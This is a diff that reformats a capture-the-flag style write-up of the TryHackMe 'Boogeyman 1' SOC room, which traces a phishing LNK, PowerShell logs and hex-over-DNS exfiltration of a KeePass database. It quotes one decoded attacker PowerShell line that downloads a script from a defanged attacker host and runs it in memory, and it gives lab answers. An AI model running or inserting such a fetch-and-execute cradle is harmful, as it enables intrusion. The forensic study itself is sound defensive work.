@@ -1,9 +1,25 @@
+<!-- viz:banner -->
+<p align="center">
+  <img src="../../../../../assets/banners/tryhackme-modules-soc-level-1-14-capstone-challenges-02-boogeyman-1.svg" alt="Boogeyman 1 banner" width="100%">
+</p>
+<!-- /viz:banner -->
+
 # TryHackMe Room: Boogeyman 1
 
 **Path:** SOC Level 1  
 **Module Type:** Challenge + Practical (Phishing to Exfiltration)  
 **Difficulty:** Intermediate  
 **Status:** Completed  
+
+<!-- viz:icons -->
+<p align="center">
+  <a href="https://tryhackme.com/room/boogeyman1"><img src="https://cdn-images.tryhackme.com/room-icons/5deeb1b1d851a202791d199d56778720.png" width="110" alt="Boogeyman 1 room icon"></a>
+</p>
+<p align="center">
+  <a href="https://tryhackme.com/room/boogeyman1"><img src="https://img.shields.io/badge/TryHackMe-Open%20room-c11111?style=for-the-badge" alt="TryHackMe: Open room"></a>
+  <img src="https://img.shields.io/badge/Difficulty-Medium-d97706?style=for-the-badge" alt="Difficulty: Medium">
+</p>
+<!-- /viz:icons -->
 
 ---
 
@@ -44,6 +60,47 @@ Attacker domains are defanged. The recovered password and card number are redact
 
 ---
 
+<!-- viz:diagram -->
+# At a Glance
+
+```mermaid
+flowchart LR
+    n0("Phishing email")
+    n1("LNK with encoded command")
+    n2("Host enumeration")
+    n3("Data exfiltrated as hex over DNS")
+    n0 --> n1
+    n1 --> n2
+    n2 --> n3
+    classDef c0 fill:#8250df,stroke:#4c2889,stroke-width:2px,color:#ffffff
+    classDef c1 fill:#1f6feb,stroke:#0b3d91,stroke-width:2px,color:#ffffff
+    classDef c2 fill:#0e8a8a,stroke:#075e5e,stroke-width:2px,color:#ffffff
+    classDef c3 fill:#2ea44f,stroke:#165c2b,stroke-width:2px,color:#ffffff
+    classDef c4 fill:#bf8700,stroke:#7d5800,stroke-width:2px,color:#ffffff
+    classDef c5 fill:#d1242f,stroke:#82071e,stroke-width:2px,color:#ffffff
+    class n0 c0
+    class n1 c2
+    class n2 c3
+    class n3 c5
+```
+
+```mermaid
+%%{init: {"theme": "base", "themeVariables": {"git0": "#111827", "gitBranchLabel0": "#ffffff", "cScale0": "#6d28d9", "cScaleLabel0": "#ffffff", "cScaleInv0": "#6d28d9", "cScale1": "#1d4ed8", "cScaleLabel1": "#ffffff", "cScaleInv1": "#1d4ed8", "cScale2": "#0f766e", "cScaleLabel2": "#ffffff", "cScaleInv2": "#0f766e", "cScale3": "#15803d", "cScaleLabel3": "#ffffff", "cScaleInv3": "#15803d", "cScale4": "#a16207", "cScaleLabel4": "#ffffff", "cScaleInv4": "#a16207", "cScale5": "#c2410c", "cScaleLabel5": "#ffffff", "cScaleInv5": "#c2410c", "cScale6": "#b91c1c", "cScaleLabel6": "#ffffff", "cScaleInv6": "#b91c1c", "cScale7": "#be185d", "cScaleLabel7": "#ffffff", "cScaleInv7": "#be185d", "cScale8": "#7e22ce", "cScaleLabel8": "#ffffff", "cScaleInv8": "#7e22ce", "cScale9": "#4338ca", "cScaleLabel9": "#ffffff", "cScaleInv9": "#4338ca", "cScale10": "#0369a1", "cScaleLabel10": "#ffffff", "cScaleInv10": "#0369a1", "cScale11": "#4d7c0f", "cScaleLabel11": "#ffffff", "cScaleInv11": "#4d7c0f"}}}%%
+mindmap
+  root((Boogeyman 1))
+    Introduction
+      Artefacts and tools
+    Email Analysis
+      Headers and attachment
+    Endpoint Security
+      PowerShell logs
+    Network Traffic Analysis
+      Exfiltration
+```
+
+---
+<!-- /viz:diagram -->
+
 # Room Notes & Task Breakdown
 
 Artefacts in `/home/ubuntu/Desktop/artefacts`: `dump.eml`, `powershell.json`, `capture.pcapng`.
@@ -81,8 +138,9 @@ The password in the mail body is a deliberate way to stop gateways opening the a
 
 `agriffin@bpakcaging[.]xyz`
 
-**Explanation:**  
-The domain misspells "packaging", imitating the real partner.
+> [!NOTE]
+> **Explanation:**  
+> The domain misspells "packaging", imitating the real partner.
 
 ---
 
@@ -90,8 +148,9 @@ The domain misspells "packaging", imitating the real partner.
 
 `julianne.westcott@hotmail.com`
 
-**Explanation:**  
-Recipient in the headers.
+> [!NOTE]
+> **Explanation:**  
+> Recipient in the headers.
 
 ---
 
@@ -99,8 +158,9 @@ Recipient in the headers.
 
 `elasticemail`
 
-**Explanation:**  
-Shown in the DKIM-Signature and List-Unsubscribe headers.
+> [!NOTE]
+> **Explanation:**  
+> Shown in the DKIM-Signature and List-Unsubscribe headers.
 
 ---
 
@@ -108,8 +168,9 @@ Shown in the DKIM-Signature and List-Unsubscribe headers.
 
 `Invoice_20230103.lnk`
 
-**Explanation:**  
-A shortcut posing as an invoice.
+> [!NOTE]
+> **Explanation:**  
+> A shortcut posing as an invoice.
 
 ---
 
@@ -117,8 +178,9 @@ A shortcut posing as an invoice.
 
 `Invoice2023!`
 
-**Explanation:**  
-Supplied to the victim in the email, which also hides the content from scanners.
+> [!NOTE]
+> **Explanation:**  
+> Supplied to the victim in the email, which also hides the content from scanners.
 
 ---
 
@@ -130,20 +192,23 @@ The encoded string is left out so this file does not carry a live payload. Decod
 iex (new-object net.webclient).downloadstring('hxxp://files[.]bpakcaging[.]xyz/update')
 ```
 
-**Explanation:**  
-Downloads a script and runs it in memory.
+> [!NOTE]
+> **Explanation:**  
+> Downloads a script and runs it in memory.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > A password protected invoice is a warning in itself
 
 ---
 
 ### Common Struggles
 
-- Not extracting the LNK before reading its arguments
+> [!WARNING]
+> - Not extracting the LNK before reading its arguments
 
 ---
 
@@ -179,8 +244,9 @@ Sorted by time they read as a session: download a tool, survey the host, open th
 
 `cdn[.]bpakcaging[.]xyz,files[.]bpakcaging[.]xyz`
 
-**Explanation:**  
-Both appear in the script blocks.
+> [!NOTE]
+> **Explanation:**  
+> Both appear in the script blocks.
 
 ---
 
@@ -188,8 +254,9 @@ Both appear in the script blocks.
 
 `seatbelt`
 
-**Explanation:**  
-A host survey tool.
+> [!NOTE]
+> **Explanation:**  
+> A host survey tool.
 
 ---
 
@@ -197,8 +264,9 @@ A host survey tool.
 
 `C:\\Users\\j.westcott\\AppData\\Local\\Packages\\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\\LocalState\\plum.sqlite`
 
-**Explanation:**  
-A SQLite database, with backslashes escaped as the question asks.
+> [!NOTE]
+> **Explanation:**  
+> A SQLite database, with backslashes escaped as the question asks.
 
 ---
 
@@ -206,8 +274,9 @@ A SQLite database, with backslashes escaped as the question asks.
 
 `Microsoft Sticky Notes`
 
-**Explanation:**  
-Shown by the package path. Users often keep passwords in notes.
+> [!NOTE]
+> **Explanation:**  
+> Shown by the package path. Users often keep passwords in notes.
 
 ---
 
@@ -215,8 +284,9 @@ Shown by the package path. Users often keep passwords in notes.
 
 `protected_data.kdbx`
 
-**Explanation:**  
-From the exfiltration commands.
+> [!NOTE]
+> **Explanation:**  
+> From the exfiltration commands.
 
 ---
 
@@ -224,8 +294,9 @@ From the exfiltration commands.
 
 `keepass`
 
-**Explanation:**  
-A KeePass password database.
+> [!NOTE]
+> **Explanation:**  
+> A KeePass password database.
 
 ---
 
@@ -233,8 +304,9 @@ A KeePass password database.
 
 `hex`
 
-**Explanation:**  
-The file is converted so it fits in DNS names.
+> [!NOTE]
+> **Explanation:**  
+> The file is converted so it fits in DNS names.
 
 ---
 
@@ -242,20 +314,23 @@ The file is converted so it fits in DNS names.
 
 `nslookup`
 
-**Explanation:**  
-Each query carries a chunk of data.
+> [!NOTE]
+> **Explanation:**  
+> Each query carries a chunk of data.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > The commands explain what the packets will contain
 
 ---
 
 ### Common Struggles
 
-- Reading events out of order
+> [!WARNING]
+> - Reading events out of order
 
 ---
 
@@ -286,8 +361,9 @@ tshark -r capture.pcapng -Y "dns.qry.name contains bpakcaging" -T fields -e dns.
 
 `python`
 
-**Explanation:**  
-Shown in the server response header.
+> [!NOTE]
+> **Explanation:**  
+> Shown in the server response header.
 
 ---
 
@@ -295,8 +371,9 @@ Shown in the server response header.
 
 `POST`
 
-**Explanation:**  
-Output is sent in the request body.
+> [!NOTE]
+> **Explanation:**  
+> Output is sent in the request body.
 
 ---
 
@@ -304,8 +381,9 @@ Output is sent in the request body.
 
 `dns`
 
-**Explanation:**  
-Matches the `nslookup` commands.
+> [!NOTE]
+> **Explanation:**  
+> Matches the `nslookup` commands.
 
 ---
 
@@ -313,8 +391,9 @@ Matches the `nslookup` commands.
 
 `[redacted]`
 
-**Explanation:**  
-Found in the earlier command output that read the notes database.
+> [!NOTE]
+> **Explanation:**  
+> Found in the earlier command output that read the notes database.
 
 ---
 
@@ -322,22 +401,25 @@ Found in the earlier command output that read the notes database.
 
 `[redacted]`
 
-**Explanation:**  
-Read after rebuilding the database and opening it with the password.
+> [!NOTE]
+> **Explanation:**  
+> Read after rebuilding the database and opening it with the password.
 
 ---
 
 ### Insight
 
+> [!TIP]
 > A strong vault password gave no protection once it was written in a sticky note
 
 ---
 
 ### Common Struggles
 
-- Reading the JSON logs unsorted
-- Rebuilding the file with duplicated or missing DNS chunks
-- Forgetting the attachment is encoded as UTF-16
+> [!WARNING]
+> - Reading the JSON logs unsorted
+> - Rebuilding the file with duplicated or missing DNS chunks
+> - Forgetting the attachment is encoded as UTF-16
 
 ---
 
@@ -367,6 +449,7 @@ Moving from email to host to network showed the full impact, not only the infect
 
 ### From a SOC / DFIR POV
 
-- Treat every credential in the vault and the card as exposed
-- Search other finance mailboxes for the same message
-- Monitor DNS for long, repetitive query names
+> [!IMPORTANT]
+> - Treat every credential in the vault and the card as exposed
+> - Search other finance mailboxes for the same message
+> - Monitor DNS for long, repetitive query names
